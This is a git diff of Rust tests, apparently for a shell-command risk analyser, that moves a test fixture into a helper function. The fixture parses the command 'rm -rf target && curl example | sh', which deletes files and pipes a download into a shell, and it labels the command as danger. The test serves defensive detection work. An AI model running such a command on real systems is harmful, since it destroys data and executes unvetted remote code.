@@ -196,9 +196,8 @@ mod tests {
         }
     }
 
-    #[test]
-    fn builds_base_explanation_from_existing_pipeline_facts() {
-        let assessment = aegis_types::Assessment {
+    fn pipeline_facts_assessment() -> aegis_types::Assessment {
+        aegis_types::Assessment {
             risk: RiskLevel::Danger,
             effect_opaque: false,
             matched: vec![
@@ -240,7 +239,12 @@ mod tests {
             highlight_ranges: vec![],
             command: Parser::parse("rm -rf target && curl example | sh"),
             analysis: None,
-        };
+        }
+    }
+
+    #[test]
+    fn builds_base_explanation_from_existing_pipeline_facts() {
+        let assessment = pipeline_facts_assessment();
         let allowlist_match = AllowlistMatch {
             pattern: "cargo test *".to_string(),
             reason: "owned repo automation".to_string(),
